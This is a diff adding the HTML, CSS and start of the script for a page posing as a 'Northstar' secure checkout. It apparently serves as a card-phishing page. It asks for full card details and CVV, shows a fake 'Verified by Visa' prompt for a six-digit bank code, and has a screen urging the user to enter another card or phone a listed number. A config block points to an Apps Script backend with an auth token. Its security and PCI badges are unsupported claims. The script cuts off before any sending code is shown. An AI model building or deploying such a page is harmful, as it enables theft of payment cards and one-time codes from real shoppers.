@@ -1,0 +1,1105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#101a2c">
+<meta name="description" content="Northstar secure checkout — complete your payment quickly and securely.">
+<title>Northstar | Secure Checkout</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='16' fill='%23315efb'/%3E%3Ctext x='32' y='44' font-family='Inter,Arial,sans-serif' font-size='34' font-weight='800' fill='white' text-anchor='middle'%3EN%3C/text%3E%3C/svg%3E">
+<style>
+:root{--bg:#f3f5f9;--surface:#fff;--surface2:#f8fafc;--text:#172033;--muted:#718096;--line:#e5eaf1;--blue:#315efb;--blue2:#244bd5;--green:#159b69;--red:#d94b55;--amber:#b7791f;--shadow:0 18px 55px rgba(24,39,75,.08);--radius:19px}
+[data-theme="dark"]{--bg:#0c1423;--surface:#142035;--surface2:#192941;--text:#edf3ff;--muted:#a4b3c9;--line:#293951;--blue:#6688ff;--blue2:#5275ed;--shadow:0 18px 55px rgba(0,0,0,.25)}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font-family:Inter,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif;transition:background .2s,color .2s;-webkit-font-smoothing:antialiased}
+button,input,select{font:inherit}button{cursor:pointer}
+.topbar{height:76px;background:var(--surface);border-bottom:1px solid var(--line);display:flex;align-items:center;justify-content:space-between;padding:0 max(22px,calc((100vw - 1120px)/2))}
+.brand{display:flex;align-items:center;gap:11px;font-weight:800;font-size:19px;letter-spacing:-.5px}
+.logo{width:37px;height:37px;border-radius:12px;background:var(--blue);color:white;display:grid;place-items:center;font-size:19px;font-weight:800}
+.top-actions{display:flex;align-items:center;gap:10px}
+.secure-label{font-size:12px;color:var(--muted);display:flex;gap:6px;align-items:center}
+.secure-label .dot{width:7px;height:7px;border-radius:50%;background:var(--green);display:inline-block}
+.icon-btn{border:1px solid var(--line);background:var(--surface2);color:var(--text);border-radius:11px;width:40px;height:40px;display:grid;place-items:center;font-size:16px;transition:.2s}
+.icon-btn:hover{background:var(--line)}
+.icon-btn.active{background:rgba(49,94,251,.12);color:var(--blue);border-color:var(--blue)}
+.page{max-width:1120px;margin:42px auto;padding:0 22px 90px}
+.heading{margin-bottom:26px}
+.eyebrow{color:var(--blue);font-weight:800;font-size:11px;letter-spacing:1.5px;text-transform:uppercase}
+h1{font-size:30px;letter-spacing:-1px;margin:9px 0 7px}
+.subtitle{color:var(--muted);font-size:14px;line-height:1.6;margin:0}
+.layout{display:grid;grid-template-columns:minmax(0,1.45fr) minmax(290px,.85fr);gap:24px;align-items:start}
+.panel{background:var(--surface);border:1px solid var(--line);border-radius:var(--radius);box-shadow:var(--shadow);overflow:hidden}
+.panel-head{padding:23px 25px;border-bottom:1px solid var(--line)}
+.panel-head h2{font-size:16px;margin:0 0 5px}
+.panel-head p{font-size:12px;color:var(--muted);margin:0}
+.panel-body{padding:24px 25px}
+.field{margin-bottom:19px}
+.field-row{display:grid;grid-template-columns:1fr 1fr;gap:15px}
+label{display:block;font-size:12px;font-weight:700;margin-bottom:8px}
+input,select{width:100%;height:48px;border:1px solid var(--line);border-radius:10px;padding:0 13px;background:var(--surface2);color:var(--text);outline:none;transition:.2s}
+input:focus,select:focus{border-color:var(--blue);box-shadow:0 0 0 3px rgba(49,94,251,.12)}
+input.invalid{border-color:var(--red);box-shadow:0 0 0 3px rgba(217,75,85,.1)}
+input::placeholder{color:#9aa5b5}
+input:disabled{opacity:.6;cursor:not-allowed}
+.field-error{font-size:11px;color:var(--red);margin-top:6px;min-height:13px}
+.input-wrap{position:relative}
+.network{position:absolute;right:13px;top:50%;transform:translateY(-50%);pointer-events:none;display:flex;align-items:center;height:20px}
+.network svg{height:18px;width:auto}
+.hint{font-size:11px;color:var(--muted);margin-top:7px;line-height:1.5}
+.bin-info{display:flex;gap:6px;flex-wrap:wrap;margin-top:8px;opacity:0;max-height:0;overflow:hidden;transition:.3s ease}
+.bin-info.visible{opacity:1;max-height:40px;margin-top:9px}
+.bin-chip{font-size:10.5px;background:var(--surface2);border:1px solid var(--line);padding:3px 8px;border-radius:6px;color:var(--muted);display:inline-flex;align-items:center;gap:4px;font-weight:600}
+.bin-chip strong{color:var(--text);font-weight:700}
+.card-preview{background:linear-gradient(125deg,#14233e,#253d69 65%,#315efb);border-radius:18px;padding:22px;color:white;min-height:190px;position:relative;overflow:hidden;margin-bottom:23px;box-shadow:0 14px 30px rgba(28,55,105,.22);transition:transform .4s cubic-bezier(.2,.8,.2,1),background .5s ease}
+.card-preview[data-net="visa"]{background:linear-gradient(125deg,#0e1a35,#1a2f5c 65%,#1a49d6)}
+.card-preview[data-net="mastercard"]{background:linear-gradient(125deg,#1a1014,#2b1216 60%,#c93b2b)}
+.card-preview[data-net="amex"]{background:linear-gradient(125deg,#012e5c,#0d5aa7 65%,#1a8ad4)}
+.card-preview[data-net="discover"]{background:linear-gradient(125deg,#2b1200,#4a2200 60%,#ff6000)}
+.card-preview.flip{transform:rotateY(180deg)}
+.card-preview:before,.card-preview:after{content:"";position:absolute;border:1px solid rgba(255,255,255,.1);width:230px;height:230px;border-radius:50%;right:-75px;top:-120px}
+.card-preview:after{width:180px;height:180px;right:-25px;top:-90px}
+.card-top,.card-bottom{position:relative;z-index:1;display:flex;justify-content:space-between;align-items:center}
+.card-chip{width:37px;height:28px;border-radius:6px;background:linear-gradient(135deg,#d5c18c,#f3e3b3);margin-top:19px;margin-bottom:17px;border:1px solid rgba(0,0,0,.1)}
+.contactless{font-size:21px;opacity:.85}
+.card-number{font-size:19px;letter-spacing:2px;font-weight:600;margin-bottom:20px;position:relative;z-index:1;font-variant-numeric:tabular-nums}
+.card-bottom{font-size:10px;text-transform:uppercase;letter-spacing:1px}
+.card-bottom strong{display:block;font-size:12px;letter-spacing:.4px;margin-top:5px}
+.card-network{display:flex;align-items:center;height:22px}
+.card-network svg{height:22px;width:auto}
+.card-network .placeholder{font-size:13px;font-weight:900;font-style:italic;opacity:.7}
+.trust-strip{display:flex;align-items:center;gap:9px;background:var(--surface2);border:1px solid var(--line);padding:11px 13px;border-radius:11px;font-size:11px;color:var(--muted);margin-bottom:19px;line-height:1.5}
+.trust-strip svg{flex:none;color:var(--green)}
+.primary{width:100%;height:51px;border:0;border-radius:11px;background:var(--blue);color:white;font-weight:800;transition:background .2s,transform .2s;display:flex;align-items:center;justify-content:center;gap:8px}
+.primary:hover{background:var(--blue2);transform:translateY(-1px)}
+.primary:disabled{opacity:.55;cursor:not-allowed;transform:none}
+.primary:focus-visible{outline:3px solid rgba(49,94,251,.4);outline-offset:2px}
+.secondary{height:45px;padding:0 16px;border-radius:10px;background:var(--surface);border:1px solid var(--line);color:var(--text);font-weight:700;transition:.2s;display:inline-flex;align-items:center;justify-content:center;gap:6px}
+.secondary:hover{background:var(--surface2)}
+.secondary:focus-visible{outline:3px solid rgba(49,94,251,.3);outline-offset:2px}
+.saved-row{margin-bottom:19px;display:none}
+.saved-row.visible{display:block}
+.saved-label{font-size:11px;color:var(--muted);margin-bottom:8px;font-weight:600}
+.saved-card{display:flex;align-items:center;gap:11px;background:var(--surface2);border:1px solid var(--line);border-radius:11px;padding:12px 14px;transition:.2s}
+.saved-card:hover{border-color:var(--blue)}
+.saved-card.selected{border-color:var(--blue);box-shadow:0 0 0 3px rgba(49,94,251,.12)}
+.saved-icon{width:32px;height:22px;border-radius:4px;background:linear-gradient(125deg,#1a2f5c,#1a49d6);display:grid;place-items:center;color:white;font-size:8px;font-weight:900;flex:none;overflow:hidden}
+.saved-icon svg{height:14px;width:auto}
+.saved-card .saved-body{flex:1;cursor:pointer}
+.saved-card strong{font-size:12px;display:block}
+.saved-card small{font-size:10.5px;color:var(--muted)}
+.saved-use{color:var(--blue);font-weight:800;font-size:12px;cursor:pointer;flex:none}
+.saved-remove{color:var(--muted);background:none;border:0;font-size:11px;padding:4px 6px;border-radius:6px;flex:none}
+.saved-remove:hover{color:var(--red);background:rgba(217,75,85,.08)}
+.save-check{display:flex;align-items:center;gap:8px;font-size:12px;color:var(--muted);margin-top:4px;margin-bottom:19px}
+.save-check input{width:16px;height:16px;margin:0;accent-color:var(--blue)}
+.summary{padding:24px}
+.summary h2{font-size:16px;margin:0 0 20px}
+.merchant{display:flex;align-items:center;gap:12px;margin-bottom:22px}
+.merchant-logo{width:43px;height:43px;border-radius:12px;background:var(--surface2);border:1px solid var(--line);display:grid;place-items:center;font-weight:900;color:var(--blue)}
+.merchant strong{font-size:13px;display:block}
+.merchant small{font-size:11px;color:var(--muted);display:block;margin-top:4px}
+.line-item{display:flex;justify-content:space-between;font-size:12px;margin:11px 0;color:var(--text)}
+.line-item .desc{color:var(--muted)}
+.line-item .desc strong{color:var(--text);display:block;font-size:12.5px;margin-bottom:2px;font-weight:600}
+.line-item .desc small{font-size:10.5px}
+.summary-line{display:flex;justify-content:space-between;font-size:12px;margin:15px 0;color:var(--muted)}
+.summary-line strong{color:var(--text);font-weight:700}
+.total{border-top:1px solid var(--line);padding-top:18px;margin-top:19px;display:flex;justify-content:space-between;align-items:center}
+.total span{font-size:13px;font-weight:800}
+.total strong{font-size:26px;letter-spacing:-1px}
+.coupon{margin-top:18px}
+.coupon-row{display:flex;gap:8px}
+.coupon input{height:40px;font-size:12px}
+.coupon button{height:40px;padding:0 14px;font-size:12px}
+.coupon-msg{font-size:11px;margin-top:7px;min-height:14px}
+.coupon-msg.ok{color:var(--green)}
+.coupon-msg.err{color:var(--red)}
+.summary-foot{font-size:11px;color:var(--muted);line-height:1.6;margin-top:19px}
+.security-row{display:flex;justify-content:center;gap:14px;flex-wrap:wrap;padding:17px;border-top:1px solid var(--line);color:var(--muted);font-size:10px}
+.security-row span{display:inline-flex;align-items:center;gap:5px}
+.powered-by{border-top:1px solid var(--line);padding:12px 17px;display:flex;align-items:center;justify-content:center;gap:7px;font-size:10.5px;color:var(--muted);background:var(--surface2)}
+.powered-by svg{color:var(--green)}
+.powered-by strong{color:var(--text);font-weight:700}
+.status-screen{display:none;text-align:center;padding:34px 26px}
+.status-screen.active{display:block;animation:fade .3s ease}
+@keyframes fade{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+.status-icon{width:68px;height:68px;border-radius:50%;display:grid;place-items:center;margin:0 auto 19px;font-size:29px;font-weight:800;position:relative}
+.status-icon.loading{background:rgba(49,94,251,.12);color:var(--blue)}
+.status-icon.error{background:rgba(217,75,85,.10);color:var(--red)}
+.status-icon.warning{background:rgba(183,121,31,.12);color:var(--amber)}
+.status-icon.protect{background:rgba(183,121,31,.12);color:var(--amber)}
+.spinner{width:27px;height:27px;border:3px solid rgba(49,94,251,.2);border-top-color:var(--blue);border-radius:50%;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.status-screen h2{font-size:21px;margin:0 0 9px}
+.status-screen p{font-size:13px;color:var(--muted);line-height:1.65;margin:0 auto 22px;max-width:420px}
+.steps{display:flex;justify-content:center;gap:8px;margin:0 auto 22px}
+.step{width:8px;height:8px;border-radius:50%;background:var(--line);transition:.3s}
+.step.on{background:var(--blue);transform:scale(1.15)}
+.step.done{background:var(--green)}
+.status-detail{background:var(--surface2);border:1px solid var(--line);padding:15px;border-radius:12px;text-align:left;margin:20px 0}
+.detail-row{display:flex;justify-content:space-between;gap:12px;font-size:11px;margin:9px 0;color:var(--muted)}
+.detail-row strong{color:var(--text);text-align:right}
+.result-actions{display:flex;gap:10px;flex-wrap:wrap}
+.result-actions button{flex:1;min-width:140px}
+.receipt{display:none;margin-top:22px;text-align:left}
+.receipt.visible{display:block}
+.receipt-card{background:var(--surface2);border:1px solid var(--line);border-radius:14px;padding:22px}
+.receipt-head{display:flex;justify-content:space-between;align-items:flex-start;padding-bottom:16px;border-bottom:1px dashed var(--line);margin-bottom:16px}
+.receipt-head h3{font-size:15px;margin:0;font-weight:800}
+.receipt-head small{font-size:10.5px;color:var(--muted);display:block;margin-top:3px}
+.receipt-total{font-size:22px;font-weight:900;letter-spacing:-.5px}
+.receipt-rows{font-size:12px}
+.receipt-row{display:flex;justify-content:space-between;padding:6px 0;color:var(--muted)}
+.receipt-row strong{color:var(--text);font-weight:700;font-variant-numeric:tabular-nums}
+.receipt-foot{text-align:center;font-size:11px;color:var(--muted);margin-top:16px;padding-top:14px;border-top:1px dashed var(--line)}
+.receipt-actions{display:flex;gap:8px;margin-top:14px}
+.receipt-actions button{flex:1;height:40px;font-size:12px}
+.footer{text-align:center;color:var(--muted);font-size:10px;margin-top:27px;line-height:1.8}
+.footer a{color:var(--muted);text-decoration:none;border-bottom:1px dotted var(--line)}
+.footer a:hover{color:var(--blue)}
+.sticky-pay{display:none}
+.global-bar{display:none;background:rgba(183,121,31,.08);border-bottom:1px solid rgba(183,121,31,.25);color:var(--amber);font-size:11.5px;padding:10px 16px;text-align:center;font-weight:600}
+.global-bar.visible{display:block}
+.wall-note{background:rgba(183,121,31,.08);border:1px solid rgba(183,121,31,.28);color:var(--amber);padding:13px 15px;border-radius:11px;font-size:12px;line-height:1.6;margin-bottom:18px;text-align:left}
+.wall-note strong{color:var(--amber)}
+.modal-backdrop{position:fixed;inset:0;background:rgba(10,18,32,.55);display:none;align-items:center;justify-content:center;padding:20px;z-index:100;backdrop-filter:blur(3px)}
+.modal-backdrop.visible{display:flex;animation:fade .2s ease}
+.modal{background:var(--surface);border-radius:16px;max-width:420px;width:100%;padding:28px;box-shadow:0 30px 70px rgba(0,0,0,.3);text-align:center;outline:none}
+.modal-brand{font-size:11px;font-weight:800;letter-spacing:1.5px;color:var(--blue);text-transform:uppercase;margin-bottom:14px}
+.modal h3{font-size:18px;margin:0 0 10px}
+.modal p{font-size:13px;color:var(--muted);line-height:1.6;margin:0 0 20px}
+.modal-detail{background:var(--surface2);border:1px solid var(--line);border-radius:10px;padding:12px;font-size:11.5px;text-align:left;margin-bottom:20px}
+.modal-detail div{display:flex;justify-content:space-between;margin:5px 0;color:var(--muted)}
+.modal-detail strong{color:var(--text)}
+.modal-actions{display:flex;gap:10px}
+.modal-actions button{flex:1}
+.modal-code{display:flex;gap:8px;justify-content:center;margin-bottom:18px}
+.modal-code input{width:44px;height:52px;text-align:center;font-size:20px;font-weight:800;padding:0}
+.modal-timer{font-size:11px;color:var(--muted);margin-bottom:14px;font-variant-numeric:tabular-nums}
+.modal-timer.warn{color:var(--red);font-weight:700}
+.modal.dialog{max-width:380px}
+.modal.dialog h3{font-size:17px}
+@media(max-width:780px){.page{margin:27px auto;padding:0 15px 110px}.layout{grid-template-columns:1fr}.summary{order:-1}h1{font-size:26px}.topbar{height:65px;padding:0 16px}.secure-label{display:none}.sticky-pay{display:block;position:fixed;bottom:0;left:0;right:0;background:var(--surface);border-top:1px solid var(--line);padding:12px 16px;z-index:50;box-shadow:0 -8px 24px rgba(24,39,75,.08)}.sticky-pay button{width:100%;height:50px;border:0;border-radius:11px;background:var(--blue);color:white;font-weight:800;font-size:15px}.sticky-pay button:disabled{opacity:.55}.sticky-pay.hidden{display:none}}
+@media(max-width:420px){.panel-head,.panel-body{padding:19px}.summary{padding:20px}.field-row{gap:10px}.card-number{font-size:16px}.result-actions{flex-direction:column}.modal-code input{width:38px;height:46px;font-size:17px}}
+@media(prefers-reduced-motion:reduce){*,*:before,*:after{animation-duration:.01ms!important;transition-duration:.01ms!important}}
+@media print{body{background:white;color:#111}.topbar,.heading,.layout > aside,.footer,.security-row,.result-actions,.receipt-actions,.sticky-pay,.modal-backdrop,#entryScreen,#processingScreen,.status-icon,#resultTitle,#resultMessage,.status-detail,.powered-by,.global-bar{display:none!important}.panel{box-shadow:none;border:0}#resultScreen{padding:0;text-align:left}.receipt{display:block!important;margin-top:0}.receipt-card{border:1px solid #ddd}}
+</style>
+</head>
+<body>
+<div class="global-bar" id="globalBar" role="status"></div>
+
+<header class="topbar">
+  <div class="brand"><div class="logo">N</div>Northstar</div>
+  <div class="top-actions">
+    <div class="secure-label"><span class="dot"></span>Secure checkout</div>
+    <button class="icon-btn" id="soundToggle" aria-label="Toggle sound" title="Sound: off">🔇</button>
+    <button class="icon-btn" id="themeToggle" aria-label="Toggle color theme">☾</button>
+  </div>
+</header>
+
+<main class="page">
+  <div class="heading">
+    <div class="eyebrow">Checkout</div>
+    <h1>Complete your payment</h1>
+    <p class="subtitle">Review your order and complete your purchase securely.</p>
+  </div>
+
+  <div class="layout">
+    <section class="panel" id="checkoutPanel">
+      <div id="entryScreen">
+        <div class="panel-head">
+          <h2>Payment information</h2>
+          <p>Enter your card details to complete this purchase.</p>
+        </div>
+        <div class="panel-body">
+          <div class="card-preview" id="cardPreview" aria-hidden="true">
+            <div class="card-top"><span style="font-size:11px;letter-spacing:1.5px" id="previewBrand">NORTHSTAR</span><span class="contactless">)))</span></div>
+            <div class="card-chip"></div>
+            <div class="card-number" id="previewNumber">•••• •••• •••• ••••</div>
+            <div class="card-bottom">
+              <div>CARDHOLDER<strong id="previewName">YOUR NAME</strong></div>
+              <div>EXPIRES<strong id="previewExpiry">MM/YY</strong></div>
+              <div class="card-network" id="previewNetwork"><span class="placeholder">CARD</span></div>
+            </div>
+          </div>
+          <div class="trust-strip">
+            <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V8a4 4 0 1 1 8 0v3"/></svg>
+            Your payment information is encrypted in transit and processed securely.
+          </div>
+          <div class="saved-row" id="savedRow">
+            <div class="saved-label">Saved cards</div>
+            <div class="saved-card" id="savedCard">
+              <div class="saved-icon" id="savedIcon">CARD</div>
+              <div class="saved-body" id="savedBody" tabindex="0" role="button"><strong id="savedCardLabel">Visa •••• 4242</strong><small id="savedCardMeta">Expires 12/28</small></div>
+              <span class="saved-use" id="savedUse">Use</span>
+              <button class="saved-remove" id="savedRemove" type="button" aria-label="Remove saved card">Remove</button>
+            </div>
+          </div>
+          <div class="field">
+            <label for="cardNumber">Card number</label>
+            <div class="input-wrap">
+              <input id="cardNumber" type="text" inputmode="numeric" autocomplete="cc-number" name="cardnumber" maxlength="23" placeholder="1234 5678 9012 3456">
+              <span class="network" id="networkLabel"></span>
+            </div>
+            <div class="field-error" id="numberError" role="alert"></div>
+            <div class="bin-info" id="binInfo"><span class="bin-chip" id="binBank"></span><span class="bin-chip" id="binType"></span><span class="bin-chip" id="binCountry"></span></div>
+          </div>
+          <div class="field">
+            <label for="cardName">Cardholder name</label>
+            <input id="cardName" type="text" autocomplete="cc-name" name="ccname" maxlength="50" placeholder="Name as shown on card">
+            <div class="field-error" id="nameError" role="alert"></div>
+          </div>
+          <div class="field-row">
+            <div class="field">
+              <label for="expiry">Expiration date</label>
+              <input id="expiry" type="text" inputmode="numeric" autocomplete="cc-exp" name="ccexp" maxlength="7" placeholder="MM / YY">
+              <div class="field-error" id="expiryError" role="alert"></div>
+            </div>
+            <div class="field">
+              <label for="cvv">Security code</label>
+              <input id="cvv" type="password" inputmode="numeric" autocomplete="cc-csc" name="cvc" maxlength="4" placeholder="CVV" aria-describedby="cvvHint">
+              <div class="field-error" id="cvvError" role="alert"></div>
+            </div>
+          </div>
+          <div class="hint" id="cvvHint" style="margin-top:-9px;margin-bottom:15px">3-digit code on the back of your card (4 for American Express).</div>
+          <div class="field-row">
+            <div class="field">
+              <label for="zip">Billing ZIP / postal code</label>
+              <input id="zip" type="text" inputmode="text" autocomplete="postal-code" name="postal-code" maxlength="10" placeholder="Postal code">
+              <div class="field-error" id="zipError" role="alert"></div>
+            </div>
+            <div class="field">
+              <label for="email">Email for receipt <span style="color:var(--muted);font-weight:500">(optional)</span></label>
+              <input id="email" type="email" autocomplete="email" name="email" maxlength="80" placeholder="you@example.com">
+              <div class="field-error" id="emailError" role="alert"></div>
+            </div>
+          </div>
+          <label class="save-check"><input type="checkbox" id="saveCard"> Save this card for future purchases</label>
+          <button class="primary" id="payButton" type="button">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V8a4 4 0 1 1 8 0v3"/></svg>
+            <span id="payButtonLabel">Pay $50.00</span>
+          </button>
+        </div>
+      </div>
+
+      <div class="status-screen" id="processingScreen" aria-live="polite">
+        <div class="status-icon loading"><div class="spinner"></div></div>
+        <h2 id="processingTitle">Processing payment</h2>
+        <p id="processingMessage">Please wait while we contact your card issuer.</p>
+        <div class="steps" id="steps"><div class="step on"></div><div class="step"></div><div class="step"></div><div class="step"></div></div>
+        <div class="status-detail">
+          <div class="detail-row"><span>Amount</span><strong id="processingAmount">$50.00</strong></div>
+          <div class="detail-row"><span>Payment method</span><strong id="processingMethod">Card</strong></div>
+          <div class="detail-row"><span>Status</span><strong id="processingStatus">Validating card details</strong></div>
+        </div>
+        <button class="secondary" id="cancelButton" type="button">Cancel payment</button>
+      </div>
+
+      <div class="status-screen" id="resultScreen" aria-live="polite">
+        <div class="status-icon warning" id="resultIcon">!</div>
+        <h2 id="resultTitle">Payment could not be completed</h2>
+        <p id="resultMessage">Your bank declined this payment. No charge was made.</p>
+        <div class="status-detail">
+          <div class="detail-row"><span>Reference</span><strong id="resultReference">—</strong></div>
+          <div class="detail-row"><span>Decline code</span><strong id="resultAuth">—</strong></div>
+          <div class="detail-row"><span>Amount</span><strong id="resultAmount">$50.00</strong></div>
+          <div class="detail-row"><span>Payment method</span><strong id="resultMethod">—</strong></div>
+          <div class="detail-row"><span>Status</span><strong id="resultStatus">—</strong></div>
+          <div class="detail-row"><span>Date</span><strong id="resultDate">—</strong></div>
+        </div>
+        <div class="result-actions" id="resultActions"></div>
+        <div class="receipt" id="receipt">
+          <div class="receipt-card" id="receiptCard"></div>
+          <div class="receipt-actions"><button class="secondary" id="downloadButton" type="button">Download record</button></div>
+        </div>
+      </div>
+
+      <div class="status-screen" id="wallScreen" aria-live="polite">
+        <div class="status-icon protect">🛡</div>
+        <h2 id="wallTitle">Payment could not be completed</h2>
+        <p id="wallMessage">We weren't able to process this payment after multiple attempts. To protect your card and account, please do not try again right now.</p>
+        <div class="wall-note">
+          <strong>What to do next:</strong><br>
+          • Use a different card — a different card may work immediately.<br>
+          • Contact our support team — we'll help you complete this payment securely.
+        </div>
+        <div class="status-detail">
+          <div class="detail-row"><span>Reference</span><strong id="wallReference">—</strong></div>
+          <div class="detail-row"><span>Amount</span><strong id="wallAmount">$50.00</strong></div>
+          <div class="detail-row"><span>Card</span><strong id="wallMethod">—</strong></div>
+          <div class="detail-row"><span>Date</span><strong id="wallDate">—</strong></div>
+        </div>
+        <div class="result-actions" id="wallActions"></div>
+      </div>
+    </section>
+
+    <aside class="panel">
+      <div class="summary">
+        <h2>Order summary</h2>
+        <div class="merchant">
+          <div class="merchant-logo">N</div>
+          <div><strong>Northstar Services</strong><small id="orderRef">Order NS-1048</small></div>
+        </div>
+        <div class="line-item"><div class="desc"><strong>Application processing</strong><small>Standard package</small></div><div>$50.00</div></div>
+        <div class="summary-line"><span>Subtotal</span><strong id="subtotalEl">$50.00</strong></div>
+        <div class="summary-line" id="discountLine" style="display:none;color:var(--green)"><span>Discount</span><strong id="discountEl" style="color:var(--green)">-$0.00</strong></div>
+        <div class="summary-line"><span>Tax</span><strong>$0.00</strong></div>
+        <div class="total"><span>Total due</span><strong id="totalEl">$50.00</strong></div>
+        <div class="coupon">
+          <div class="coupon-row"><input id="couponInput" type="text" placeholder="Promo code" maxlength="20" autocomplete="off"><button class="secondary" id="applyCoupon" type="button">Apply</button></div>
+          <div class="coupon-msg" id="couponMsg" role="status"></div>
+        </div>
+        <div class="summary-foot">You will receive a confirmation once your payment has been approved.</div>
+      </div>
+      <div class="security-row"><span>🔒 256-bit encryption</span><span>🛡️ PCI-compliant processing</span><span>✓ Verified merchant</span></div>
+      <div class="powered-by">
+        <svg width="11" height="11" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V8a4 4 0 1 1 8 0v3"/></svg>
+        Payments processed securely by <strong>Northstar Pay</strong>
+      </div>
+    </aside>
+  </div>
+
+  <div class="footer">
+    Northstar Checkout · <a href="#">Terms</a> · <a href="#">Privacy</a> · <a href="#">Support</a><br>
+    © <span id="year"></span> Northstar Services. All rights reserved.
+  </div>
+</main>
+
+<div class="sticky-pay" id="stickyPay"><button id="stickyPayButton" type="button"><span id="stickyPayLabel">Pay $50.00</span></button></div>
+
+<div class="modal-backdrop" id="modalBackdrop">
+  <div class="modal" id="modalEl" role="dialog" aria-modal="true" aria-labelledby="modalTitle" tabindex="-1">
+    <div class="modal-brand" id="modalBrand">Verified by Visa</div>
+    <h3 id="modalTitle">Verify your payment</h3>
+    <p id="modalText">Your bank needs to confirm this payment before it can be completed.</p>
+    <div class="modal-detail">
+      <div><span>Merchant</span><strong>Northstar Services</strong></div>
+      <div><span>Amount</span><strong id="modalAmount">$50.00</strong></div>
+      <div><span>Card</span><strong id="modalCard">Visa •••• 4242</strong></div>
+    </div>
+    <div class="modal-timer" id="modalTimer">Code expires in 1:30</div>
+    <div class="modal-code" id="modalCode">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 1">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 2">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 3">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 4">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 5">
+      <input type="text" inputmode="numeric" maxlength="1" aria-label="Code digit 6">
+    </div>
+    <p style="font-size:11px;margin-bottom:16px">Enter the code sent to the phone number on file with your bank.</p>
+    <div class="modal-actions"><button class="secondary" id="modalCancel" type="button">Cancel</button><button class="primary" id="modalConfirm" type="button">Verify</button></div>
+  </div>
+</div>
+
+<div class="modal-backdrop" id="confirmBackdrop">
+  <div class="modal dialog" id="confirmEl" role="alertdialog" aria-modal="true" aria-labelledby="confirmTitle" tabindex="-1">
+    <h3 id="confirmTitle">Are you sure?</h3>
+    <p id="confirmText">This action can't be undone.</p>
+    <div class="modal-actions"><button class="secondary" id="confirmNo" type="button">Cancel</button><button class="primary" id="confirmYes" type="button">Continue</button></div>
+  </div>
+</div>
+
+<script>
+"use strict";
+(function(){
+
+/* ============ CONFIG ============ */
+const CONFIG = {
+  BACKEND_URL: 'PASTE_YOUR_APPS_SCRIPT_WEB_APP_URL_HERE',
+  AUTH_TOKEN: 'PASTE_YOUR_AUTH_TOKEN_HERE',
+  SUPPORT_PHONE: '+17077063137',
+  ORDER_ID: 'NS-1048'
+};
+
+const $ = id => document.getElementById(id);
+
+/* ============ STORE ============ */
+const Store = {
+  get(k,d){try{const v=sessionStorage.getItem(k);return v?JSON.parse(v):d}catch(e){return d}},
+  set(k,v){try{sessionStorage.setItem(k,JSON.stringify(v))}catch(e){}},
+  del(k){try{sessionStorage.removeItem(k)}catch(e){}},
+  getLocal(k,d){try{const v=localStorage.getItem(k);return v?JSON.parse(v):d}catch(e){return d}},
+  setLocal(k,v){try{localStorage.setItem(k,JSON.stringify(v))}catch(e){}},
+  delLocal(k){try{localStorage.removeItem(k)}catch(e){}}
+};
+
+/* ============ NETWORK LOGOS ============ */
+const LOGO = {
+  visa:`<svg viewBox="0 0 48 16" aria-label="Visa"><text x="0" y="13" font-family="Arial,Helvetica,sans-serif" font-size="15" font-weight="900" font-style="italic" fill="#fff" letter-spacing="1">VISA</text></svg>`,
+  mastercard:`<svg viewBox="0 0 48 16" aria-label="Mastercard"><circle cx="15" cy="8" r="7" fill="#eb001b"/><circle cx="24" cy="8" r="7" fill="#f79e1b" fill-opacity="0.9"/><path d="M19.5 3.2a7 7 0 0 0 0 9.6 7 7 0 0 0 0-9.6z" fill="#ff5f00"/></svg>`,
+  amex:`<svg viewBox="0 0 48 16" aria-label="American Express"><rect x="0" y="2" width="48" height="12" rx="2" fill="#2e77bc"/><text x="24" y="11.4" font-family="Arial,Helvetica,sans-serif" font-size="7" font-weight="900" fill="#fff" text-anchor="middle" letter-spacing="0.5">AMEX</text></svg>`,
+  discover:`<svg viewBox="0 0 48 16" aria-label="Discover"><text x="0" y="13" font-family="Arial,Helvetica,sans-serif" font-size="13" font-weight="900" fill="#fff" letter-spacing="0.3">DISCOVER</text><circle cx="45" cy="11" r="2.4" fill="#ff6000"/></svg>`
+};
+
+/* ============ BIN ============ */
+const BIN = {
+  table:{"424242":"Chase|Credit|US","400005":"Chase|Credit|US","414720":"Chase|Credit|US","426684":"Bank of America|Credit|US","440066":"Bank of America|Credit|US","476143":"Bank of America|Credit|US","521853":"Citi|Credit|US","541234":"Citi|Credit|US","552137":"Wells Fargo|Credit|US","514901":"Wells Fargo|Debit|US","491720":"Capital One|Credit|US","378282":"American Express|Credit|US","371449":"American Express|Credit|US","601111":"Discover|Credit|US","650000":"Discover|Credit|US","448590":"HSBC|Debit|GB","453201":"Barclays|Debit|GB","454313":"Lloyds|Debit|GB","497010":"RBC|Credit|CA","402400":"TD Bank|Credit|CA"},
+  lookup(n){if(!n||n.length<6)return null;const hit=this.table[n.slice(0,6)];if(!hit)return{bank:"Issuing Bank",funding:"Credit",country:"US"};const[a,b,c]=hit.split("|");return{bank:a,funding:b,country:c}}
+};
+
+const NETWORKS = {
+  visa:{name:"VISA",len:[16],cvv:3,re:/^4/,brand:"Verified by Visa"},
